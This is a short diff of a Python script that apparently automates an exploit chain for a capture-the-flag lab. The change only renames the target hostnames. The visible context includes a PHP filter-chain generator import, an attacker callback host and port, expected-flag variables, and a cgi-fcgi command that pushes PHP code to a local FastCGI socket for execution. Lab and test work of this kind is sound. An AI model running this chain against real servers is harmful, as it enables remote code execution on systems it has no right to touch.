@@ -20,9 +20,9 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 import requests
 from php_filter_chain_generator import generate_filter_chain
 
-BASE = "http://collect.htb"
-FORUM = "http://forum.collect.htb"
-DEVELOPERS = "http://developers.collect.htb"
+BASE = "http://collect.trytopwn.test"
+FORUM = "http://forum.collect.trytopwn.test"
+DEVELOPERS = "http://developers.collect.trytopwn.test"
 CALLBACK_HOST = "pollution-attacker"
 CALLBACK_PORT = 8001
 EXPECTED_WEB = os.environ["EXPECTED_WEB_FLAG"]
@@ -306,7 +306,7 @@ def run_victor_php(session_id: str, php_code: str, developer_auth: tuple[str, st
         + "SCRIPT_NAME=/var/www/developers/public/index.php "
         + "REQUEST_URI='/index.php?page=home' "
         + "QUERY_STRING='page=home' "
-        + "HTTP_HOST=developers.collect.htb "
+        + "HTTP_HOST=developers.collect.trytopwn.test "
         + "REQUEST_METHOD=POST "
         + "/usr/bin/cgi-fcgi -bind -connect 127.0.0.1:9000"
     )
